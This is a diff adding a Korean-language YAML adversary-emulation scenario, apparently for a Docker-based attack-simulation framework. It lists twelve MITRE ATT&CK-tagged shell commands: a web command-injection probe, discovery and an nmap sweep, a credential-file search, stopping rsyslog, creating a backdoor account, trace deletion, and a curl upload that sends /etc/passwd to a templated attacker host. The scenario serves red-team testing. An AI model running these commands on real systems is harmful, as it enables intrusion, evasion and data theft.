@@ -1,0 +1,85 @@
+scenario: 리눅스 웹 서버 침투 및 데이터 유출 (템플릿 변수 버전)
+tests:
+# Step 1: 웹 서버 익스플로잇 시도
+- technique: T1190
+  command: "curl -sk -X POST http://{{VICTIM_IP}}/admin -d 'cmd=id' | head -5"
+  executor: bash
+  target: attacker
+  execution_mode: docker
+
+# Step 2: 시스템 정보 수집
+- technique: T1082
+  command: "uname -a && cat /etc/os-release 2>/dev/null && uptime"
+  executor: bash
+  target: attacker
+  execution_mode: docker
+
+# Step 3: 네트워크 정보 수집
+- technique: T1016
+  command: "ip addr && netstat -ant 2>/dev/null || ss -ant"
+  executor: bash
+  target: attacker
+  execution_mode: docker
+
+# Step 4: 원격 호스트 탐색
+- technique: T1018
+  command: "nmap -sn {{SUBNET}} 2>/dev/null | grep 'Nmap scan report'"
+  executor: bash
+  target: attacker
+  execution_mode: docker
+
+# Step 5: 프로세스 목록 수집
+- technique: T1057
+  command: "ps aux"
+  executor: bash
+  target: attacker
+  execution_mode: docker
+
+# Step 6: 자격 증명 탐색
+- technique: T1552.001
+  command: "find /home /root /etc -name '*.conf' -o -name '*.key' -o -name 'credentials' 2>/dev/null | head -20"
+  executor: bash
+  target: victim
+  execution_mode: docker
+
+# Step 7: 로깅 비활성화 (방어 회피)
+- technique: T1562.001
+  command: "service rsyslog stop 2>/dev/null; echo 'rsyslog stopped'"
+  executor: bash
+  target: victim
+  execution_mode: docker
+
+# Step 8: 파일 전송 (공격자→피해자)
+- technique: T1105
+  command: "sshpass -p '{{VICTIM_PASSWORD}}' scp -o StrictHostKeyChecking=no /etc/hostname {{VICTIM_USER}}@{{VICTIM_IP}}:/tmp/transferred_file"
+  executor: bash
+  target: attacker
+  execution_mode: docker
+
+# Step 9: 악성 계정 생성 (지속성)
+- technique: T1136.001
+  command: "useradd -M -N -r -s /bin/bash -c evil_account evil_user 2>/dev/null || echo 'user already exists'"
+  executor: bash
+  target: victim
+  execution_mode: docker
+
+# Step 10: 데이터 압축 (수집)
+- technique: T1560.001
+  command: "mkdir -p {{LOOT_DIR}} && zip {{LOOT_DIR}}/data.zip /var/log/{w,b}tmp 2>/dev/null && ls -la {{LOOT_DIR}}/data.zip"
+  executor: bash
+  target: victim
+  execution_mode: docker
+
+# Step 11: 흔적 삭제
+- technique: T1070.004
+  command: "rm -f /tmp/transferred_file && echo 'traces removed'"
+  executor: bash
+  target: victim
+  execution_mode: docker
+
+# Step 12: 데이터 유출 (C2 서버로 전송)
+- technique: T1041
+  command: "tar czf {{LOOT_DIR}}/exfil.tar.gz /etc/passwd /etc/hostname 2>/dev/null && curl -sk -X POST http://{{ATTACKER_IP}}:8080/upload -F 'file=@{{LOOT_DIR}}/exfil.tar.gz' || echo 'exfil attempted'"
+  executor: bash
+  target: victim
+  execution_mode: docker
